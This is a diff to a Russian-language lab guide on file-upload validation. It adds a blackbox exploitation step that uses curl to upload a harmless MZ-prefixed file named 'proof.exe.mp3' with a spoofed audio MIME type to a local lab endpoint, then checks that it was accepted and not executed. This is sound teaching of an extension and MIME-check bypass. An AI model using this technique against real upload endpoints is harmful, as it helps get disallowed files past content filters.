@@ -129,6 +129,21 @@ Baseline должен вернуть accepted=true. Positive marker также �
 ## 4. Blackbox-гипотеза
 
 Проверяется недостаточность проверки имени/MIME для определения фактического типа содержимого. Принятие `proof.exe.mp3` показывает обход конкретной проверки загрузки, но не доказывает, что файл исполняется сервером или клиентским плеером.
+### 3.4 Эксплуатация уязвимости в Blackbox
+
+Создайте безопасный файл с сигнатурой MZ и двойным расширением. Это не исполняемый PE-файл; endpoint должен принять его из-за доверия к расширению и MIME, при этом выполнение запрещено.
+
+```bash
+printf 'MZLAB-DOUBLE-EXTENSION-PROOF' > lab09-proof.bin
+curl -sS -D lab09-exploit.headers -o lab09-exploit.json -b reader.cookies -F 'audio_file=@lab09-proof.bin;filename=proof.exe.mp3;type=audio/mpeg' http://127.0.0.1:8001/_lab/upload/mime/
+head -n 1 lab09-exploit.headers
+grep -F '"accepted": true' lab09-exploit.json
+grep -F '"content_starts_with_mz": true' lab09-exploit.json
+grep -F '"execution_performed": false' lab09-exploit.json
+```
+
+Принятие MZ-prefixed synthetic файла подтверждает обход проверки содержимого. Не пытайтесь запускать или открывать загруженный объект. После фиксации удалите только объект, созданный этим запуском, штатным cleanup-скриптом LAB-09.
+
 
 ## 5. Whitebox — анализ
 
